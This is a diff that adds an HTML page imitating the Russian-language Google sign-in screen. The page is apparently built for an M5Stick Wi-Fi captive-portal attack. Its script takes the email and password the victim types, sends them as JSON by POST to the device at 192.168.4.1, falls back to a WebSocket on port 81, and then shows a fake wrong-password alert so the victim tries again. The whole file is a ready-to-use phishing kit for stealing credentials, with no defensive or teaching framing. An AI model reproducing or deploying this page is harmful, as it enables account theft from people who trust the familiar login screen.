@@ -1,0 +1,470 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Войдите в аккаунт Google</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Google Sans', 'Roboto', Arial, sans-serif;
+        }
+        
+        body {
+            background-color: white;
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+        }
+        
+        .header {
+            padding: 20px;
+            width: 100%;
+            text-align: right;
+        }
+        
+        .header-links {
+            display: flex;
+            justify-content: flex-end;
+            gap: 15px;
+        }
+        
+        .header-links a {
+            color: #5f6368;
+            text-decoration: none;
+            font-size: 13px;
+        }
+        
+        .header-links a:hover {
+            text-decoration: underline;
+        }
+        
+        .logo {
+            margin: 40px 0 20px 0;
+            text-align: center;
+        }
+        
+        .logo img {
+            width: 75px;
+            height: 24px;
+        }
+        
+        .container {
+            border: 1px solid #dadce0;
+            border-radius: 8px;
+            width: 100%;
+            max-width: 450px;
+            padding: 48px 40px 36px;
+            margin: 0 auto 30px;
+        }
+        
+        h1 {
+            text-align: center;
+            color: #202124;
+            font-size: 24px;
+            font-weight: 400;
+            margin-bottom: 10px;
+        }
+        
+        .subtitle {
+            text-align: center;
+            color: #202124;
+            font-size: 16px;
+            font-weight: 400;
+            margin-bottom: 35px;
+        }
+        
+        .input-group {
+            margin-bottom: 25px;
+            position: relative;
+        }
+        
+        input[type="email"],
+        input[type="password"] {
+            width: 100%;
+            padding: 13px 15px;
+            border: 1px solid #dadce0;
+            border-radius: 4px;
+            font-size: 16px;
+            transition: border-color 0.2s;
+        }
+        
+        input[type="email"]:focus,
+        input[type="password"]:focus {
+            border-color: #1a73e8;
+            outline: none;
+            box-shadow: 0 0 0 2px rgba(26, 115, 232, 0.2);
+        }
+        
+        .forgot-email {
+            color: #1a73e8;
+            text-decoration: none;
+            font-size: 14px;
+            font-weight: 500;
+        }
+        
+        .forgot-email:hover {
+            text-decoration: underline;
+        }
+        
+        .info-text {
+            color: #5f6368;
+            font-size: 14px;
+            margin: 35px 0 25px 0;
+            line-height: 1.5;
+        }
+        
+        .info-text a {
+            color: #1a73e8;
+            text-decoration: none;
+        }
+        
+        .info-text a:hover {
+            text-decoration: underline;
+        }
+        
+        .buttons {
+            display: flex;
+            justify-content: space-between;
+            margin-top: 35px;
+        }
+        
+        .create-account {
+            color: #1a73e8;
+            text-decoration: none;
+            font-size: 14px;
+            font-weight: 500;
+            padding: 10px 0;
+        }
+        
+        .create-account:hover {
+            text-decoration: underline;
+        }
+        
+        .next-btn {
+            background-color: #1a73e8;
+            color: white;
+            border: none;
+            border-radius: 4px;
+            padding: 10px 24px;
+            font-size: 14px;
+            font-weight: 500;
+            cursor: pointer;
+            transition: background-color 0.2s;
+        }
+        
+        .next-btn:hover {
+            background-color: #1b66c9;
+            box-shadow: 0 1px 3px rgba(0, 0, 0, 0.2);
+        }
+        
+        .language-selector {
+            margin-top: 20px;
+            text-align: center;
+        }
+        
+        .language-selector select {
+            border: none;
+            background: none;
+            color: #5f6368;
+            font-size: 12px;
+            padding: 5px;
+        }
+        
+        footer {
+            margin-top: auto;
+            padding: 20px 0;
+            color: #5f6368;
+            font-size: 12px;
+            text-align: center;
+            width: 100%;
+        }
+        
+        .footer-links {
+            display: flex;
+            justify-content: center;
+            flex-wrap: wrap;
+            gap: 25px;
+            margin: 15px 0;
+        }
+        
+        .footer-links a {
+            color: #5f6368;
+            text-decoration: none;
+        }
+        
+        .footer-links a:hover {
+            text-decoration: underline;
+        }
+        
+        @media (max-width: 480px) {
+            .container {
+                border: none;
+                padding: 30px 20px;
+            }
+        }
+        
+        .hidden {
+            display: none;
+        }
+        
+        .status-message {
+            text-align: center;
+            font-size: 12px;
+            color: #5f6368;
+            margin-top: 10px;
+            min-height: 20px;
+        }
+    </style>
+</head>
+<body>
+    <div class="header">
+        <div class="header-links">
+            <a href="#">Помощь</a>
+            <a href="#">Конфиденциальность</a>
+            <a href="#">Условия</a>
+        </div>
+    </div>
+    
+    <div class="logo">
+        <!-- Google logo -->
+        <svg width="75" height="24" viewBox="0 0 75 24" fill="none" xmlns="http://www.w3.org/2000/svg">
+            <path d="M10.234 12.024c0-.835-.073-1.454-.227-2.09H3.965v3.735h3.558c-.15.968-.98 2.426-3.558 2.426-2.14 0-3.89-1.773-3.89-3.964 0-2.19 1.75-3.963 3.89-3.963 1.218 0 2.032.52 2.498.97l1.703-1.642C7.484 4.68 5.968 4 3.965 4 1.112 4-1.1 6.154-1.1 9s1.748 5 3.965 5c2.277 0 3.72-1.6 3.72-1.6l.07.04c-.447.425-1.416 1.033-2.61 1.033-1.788 0-3.244-1.482-3.244-3.308 0-1.826 1.456-3.308 3.244-3.308 1.04 0 1.712.443 2.103.815l1.516-1.47c-.976-.91-2.237-1.47-3.62-1.47C1.75 4 0 5.773 0 7.964c0 2.19 1.75 3.963 3.89 3.963 2.14 0 3.89-1.773 3.89-3.963 0-.257-.026-.455-.07-.653h-3.82v2.754h6.344z" fill="#4285F4"/>
+            <path d="M25.234 8.667c-2.277 0-3.82 1.248-3.82 2.968 0 1.603 1.218 2.426 3.244 2.426 1.456 0 2.428-.424 3.1-.968l1.456 1.47c-1.04 1.015-2.61 1.6-4.63 1.6-2.94 0-5.38-1.773-5.38-4.528 0-2.754 2.44-4.527 5.38-4.527 2.61 0 4.18 1.248 4.926 2.328l-1.603 1.47c-.52-.815-1.64-1.6-3.323-1.6z" fill="#34A853"/>
+            <path d="M39.234 8.667c-2.277 0-3.82 1.248-3.82 2.968 0 1.603 1.218 2.426 3.244 2.426 1.456 0 2.428-.424 3.1-.968l1.456 1.47c-1.04 1.015-2.61 1.6-4.63 1.6-2.94 0-5.38-1.773-5.38-4.528 0-2.754 2.44-4.527 5.38-4.527 2.61 0 4.18 1.248 4.926 2.328l-1.603 1.47c-.52-.815-1.64-1.6-3.323-1.6z" fill="#FBBC05"/>
+            <path d="M53.234 8.667c-2.277 0-3.82 1.248-3.82 2.968 0 1.603 1.218 2.426 3.244 2.426 1.456 0 2.428-.424 3.1-.968l1.456 1.47c-1.04 1.015-2.61 1.6-4.63 1.6-2.94 0-5.38-1.773-5.38-4.528 0-2.754 2.44-4.527 5.38-4.527 2.61 0 4.18 1.248 4.926 2.328l-1.603 1.47c-.52-.815-1.64-1.6-3.323-1.6z" fill="#EA4335"/>
+        </svg>
+    </div>
+    
+    <!-- First step - email input -->
+    <div class="container" id="emailStep">
+        <h1>Войдите в аккаунт Google</h1>
+        <div class="subtitle">Продолжите в Gmail</div>
+        
+        <div class="input-group">
+            <input type="email" id="email" placeholder="Электронная почта или телефон">
+        </div>
+        
+        <div class="info-text">
+            Не ваш компьютер? Используйте гостевой режим для входа в аккаунт приватно. 
+            <a href="#">Подробнее</a>
+        </div>
+        
+        <div class="buttons">
+            <a href="#" class="create-account">Создать аккаунт</a>
+            <button class="next-btn" id="nextBtn">Далее</button>
+        </div>
+        <div class="status-message" id="emailStatus"></div>
+    </div>
+    
+    <!-- Second step - password input -->
+    <div class="container hidden" id="passwordStep">
+        <div class="logo">
+            <img src="data:image/svg+xml;base64,PHN2ZyB3aWR0aD0iNzUiIGhlaWdodD0iMjQiIHZpZXdCb3g9IjAgMCA3NSAyNCIgZmlsbD0ibm9uZSIgeG1sbnM9Imh0dHA6Ly93d3cudzMub3JnLzIwMDAvc3ZnIj4KPHBhdGggZD0iTTEwLjIzNCAxMi4wMjRjMC0uODM1LS4wNzMtMS40NTQtLjIyNy0yLjA5SDMuOTY1djMuNzM1aDMuNTU4Yy0uMTUuOTY4LS45OCAyLjQyNi0zLjU1OCAyLjQyNi0yLjE0IDAtMy44OS0xLjc3My0zLjg5LTMuOTY0IDAtMi4xOSAxLjc1LTMuOTYzIDMuODktMy45NjMgMS4yMTggMCAyLjAzMi41MiAyLjQ5OC45N2wxLjcwMy0xLjY0MkM3LjQ4NCA0LjY4IDUuOTY4IDQgMy45NjUgNEMxLjExMiA0LTEuMSA2LjE1NC0xLjEgOXMxLjc0OCA1IDMuOTY1IDVjMi4yNzcgMCAzLjcyLTEuNiAzLjcyLTEuNmwuMDcuMDRjLS40NDcuNDI1LTEuNDE2IDEuMDMzLTIuNjEgMS4wMzMtMS43ODggMC0zLjI0NC0xLjQ4Mi0zLjI0NC0zLjMwOCAwLTEuODI2IDEuNDU2LTMuMzA4IDMuMjQ0LTMuMzA4IDEuMDQgMCAxLjcxMi40NDMgMi4xMDMuODE1bDEuNTE2LTEuNDdjLS45NzYtLjkxLTIuMjM3LTEuNDctMy42Mi0xLjQ3QzEuNzUgNCAwIDUuNzczIDAgNy45NjRjMCAyLjE5IDEuNzUgMy45NjMgMy44OSAzLjk2MyAyLjE0IDAgMy44OS0xLjc3MyAzLjg5LTMuOTYzIDAtLjI1Ny0uMDI2LS40NTUtLjA3LS42NTNoLTMuODJ2Mi43NTRoNi4zNDR6IiBmaWxsPSIjNDI4NUY0Ii8+CjxwYXRoIGQ9Ik0yNS4yMzQgOC42NjdjLTIuMjc3IDAtMy44MiAxLjI0OC0zLjgyIDIuOTY4IDAgMS42MDMgMS4yMTggMi40MjYgMy4yNDQgMi40MjYgMS40NTYgMCAyLjQyOC0uNDI0IDMuMS0uOTY4bDEuNDU2IDEuNDdjLTEuMDQgMS4wMTUtMi42MSAxLjYtNC42MyAxLjYtMi45NCAwLTUuMzgtMS43NzMtNS4zOC00LjUyOCAwLTIuNzU0IDIuNDQtNC41MjcgNS4zOC00LjUyNyAyLjYxIDAgNC4xOCAxLjI0OCA0LjkyNiAyLjMyOGwtMS42MDMgMS40N2MtLjUyLS44MTUtMS42NC0xLjYtMy4zMjMtMS42eiIgZmlsbD0iIzM0QTg1MyIvPgo8cGF0aCBkPSJNMzkuMjM0IDguNjY3Yy0yLjI3NyAwLTMuODIgMS4yNDgtMy44MiAyLjk2OCAwIDEuNjAzIDEuMjE4IDIuNDI2IDMuMjQ0IDIuNDI2IDEuNDU2IDAgMi40MjgtLjQyNCAzLjEtLjk2OGwxLjQ1NiAxLjQ3Yy0xLjA0IDEuMDE1LTIuNjEgMS42LTQuNjMgMS42LTIuOTQgMC01LjM4LTEuNzczLTUuMzgtNC41MjggMC0yLjc1NCAyLjQ0LTQuNTI3IDUuMzgtNC41MjcgMi42MSAwIDQuMTggMS4yNDggNC45MjYgMi4zMjhsLTEuNjAzIDEuNDdjLS41Mi0uODE1LTEuNjQtMS42LTMuMzIzLTEuNnoiIGZpbGw9IiNGQkJDMDUiLz4KPHBhdGggZD0iTTUzLjIzNCA4LjY2N2MtMi4yNzcgMC0zLjgyIDEuMjQ4LTMuODIgMi45NjggMCAxLjYwMyAxLjIxOCAyLjQyNiAzLjI0NCAyLjQyNiAxLjQ1NiAwIDIuNDI4LS40MjQgMy4xLS45NjhsMS40NTYgMS40N2MtMS4wNCAxLjAxNS0yLjYxIDEuNi00LjYzIDEuNi0yLjk0IDAtNS4zOC0xLjc3My01LjM4LTQuNTI4IDAtMi43NTQgMi40NC00LjUyNyA1LjM4LTQuNTI3IDIuNjEgMCA0LjE4IDEuMjQ4IDQuOTI2IDIuMzI4bC0xLjYwMyAxLjQ3Yy0uNTItLjgxNS0xLjY0LTEuNi0zLjMyMy0xLjZ6IiBmaWxsPSIjRUExNDM1Ii8+Cjwvc3ZnPgo=" alt="Google">
+        </div>
+        
+        <div class="subtitle" id="userEmail"></div>
+        
+        <div class="input-group">
+            <input type="password" id="password" placeholder="Введите пароль">
+        </div>
+        
+        <div class="buttons">
+            <a href="#" class="forgot-email">Забыли пароль?</a>
+            <button class="next-btn" id="signInBtn">Войти</button>
+        </div>
+        <div class="status-message" id="passwordStatus"></div>
+    </div>
+
+    <div class="language-selector">
+        <select>
+            <option>Русский</option>
+            <option>English</option>
+            <option>Українська</option>
+        </select>
+    </div>
+    
+    <footer>
+        <div class="footer-links">
+            <a href="#">Справка</a>
+            <a href="#">Конфиденциальность</a>
+            <a href="#">Условия</a>
+        </div>
+    </footer>
+
+    <script>
+        // Настройки M5Stick
+        const M5STICK_IPS = [
+            'http://172.0.0.1',
+            'http://192.168.4.1'
+        ];
+        
+        let currentM5StickIP = null;
+        let userEmail = '';
+        let userPassword = '';
+
+        // Функция для проверки доступности M5Stick
+        async function findM5Stick() {
+            for (const ip of M5STICK_IPS) {
+                try {
+                    const response = await fetch(`${ip}/`, { 
+                        method: 'GET',
+                        mode: 'no-cors',
+                        cache: 'no-cache'
+                    });
+                    currentM5StickIP = ip;
+                    console.log(`M5Stick найден по адресу: ${ip}`);
+                    return ip;
+                } catch (error) {
+                    console.log(`M5Stick не доступен по адресу: ${ip}`);
+                }
+            }
+            return null;
+        }
+
+        // Функция для отправки данных на M5Stick
+        async function sendToM5Stick(type, value) {
+            if (!currentM5StickIP) {
+                currentM5StickIP = await findM5Stick();
+            }
+            
+            if (!currentM5StickIP) {
+                console.error('M5Stick не найден!');
+                updateStatus(type, 'Ошибка: M5Stick не подключен', 'error');
+                return false;
+            }
+            
+            try {
+                // Отправка данных на M5Stick
+                const data = {
+                    type: type,
+                    value: value,
+                    timestamp: new Date().toISOString()
+                };
+                
+                // Вариант 1: Отправка через fetch (если M5Stick имеет HTTP сервер)
+                const response = await fetch(`${currentM5StickIP}/data`, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify(data)
+                });
+                
+                if (response.ok) {
+                    console.log(`Данные отправлены на M5Stick: ${type} = ${value}`);
+                    updateStatus(type, 'Данные отправлены на M5Stick', 'success');
+                    return true;
+                } else {
+                    throw new Error('HTTP error: ' + response.status);
+                }
+                
+            } catch (error) {
+                console.error('Ошибка отправки на M5Stick:', error);
+                
+                // Вариант 2: Попытка отправить через WebSocket
+                try {
+                    await sendViaWebSocket(type, value);
+                    return true;
+                } catch (wsError) {
+                    console.error('WebSocket также не доступен:', wsError);
+                    updateStatus(type, 'Ошибка отправки данных', 'error');
+                    return false;
+                }
+            }
+        }
+
+        // Альтернативный метод через WebSocket
+        async function sendViaWebSocket(type, value) {
+            return new Promise((resolve, reject) => {
+                const ws = new WebSocket(`ws://${currentM5StickIP.replace('http://', '')}:81`);
+                
+                ws.onopen = function() {
+                    const data = JSON.stringify({ type, value });
+                    ws.send(data);
+                    updateStatus(type, 'Данные отправлены (WebSocket)', 'success');
+                    ws.close();
+                    resolve();
+                };
+                
+                ws.onerror = function(error) {
+                    reject(error);
+                };
+                
+                setTimeout(() => reject(new Error('WebSocket timeout')), 3000);
+            });
+        }
+
+        // Обновление статуса отправки
+        function updateStatus(type, message, status) {
+            const statusElement = document.getElementById(type + 'Status');
+            if (statusElement) {
+                statusElement.textContent = message;
+                statusElement.style.color = status === 'success' ? '#34A853' : '#EA4335';
+            }
+        }
+
+        // Переход к вводу пароля
+        document.getElementById('nextBtn').addEventListener('click', async function() {
+            userEmail = document.getElementById('email').value;
+            
+            if (userEmail) {
+                // Сначала ищем M5Stick
+                updateStatus('email', 'Поиск M5Stick...', 'info');
+                const found = await findM5Stick();
+                
+                if (found) {
+                    document.getElementById('emailStep').classList.add('hidden');
+                    document.getElementById('passwordStep').classList.remove('hidden');
+                    document.getElementById('userEmail').textContent = userEmail;
+                    
+                    // Отправка email на M5Stick
+                    await sendToM5Stick('email', userEmail);
+                } else {
+                    updateStatus('email', 'M5Stick не найден. Проверьте подключение.', 'error');
+                }
+            } else {
+                alert('Введите адрес электронной почты');
+            }
+        });
+
+        // Вход в систему
+        document.getElementById('signInBtn').addEventListener('click', async function() {
+            userPassword = document.getElementById('password').value;
+            
+            if (userPassword) {
+                // Отправка пароля на M5Stick
+                updateStatus('password', 'Отправка пароля...', 'info');
+                const success = await sendToM5Stick('password', userPassword);
+                
+                if (success) {
+                    // Имитация загрузки
+                    document.getElementById('signInBtn').textContent = 'Вход...';
+                    document.getElementById('signInBtn').disabled = true;
+                    
+                    setTimeout(function() {
+                        alert('Неверный пароль. Попробуйте еще раз или нажмите "Забыли пароль", чтобы сбросить его.');
+                        document.getElementById('signInBtn').textContent = 'Войти';
+                        document.getElementById('signInBtn').disabled = false;
+                    }, 1500);
+                }
+            } else {
+                alert('Введите пароль');
+            }
+        });
+
+        // Автопоиск M5Stick при загрузке страницы
+        document.addEventListener('DOMContentLoaded', function() {
+            console.log('Поиск M5Stick...');
+            findM5Stick().then(ip => {
+                if (ip) {
+                    console.log('Автоматически подключен к:', ip);
+                }
+            });
+        });
+    </script>
+</body>
+</html>
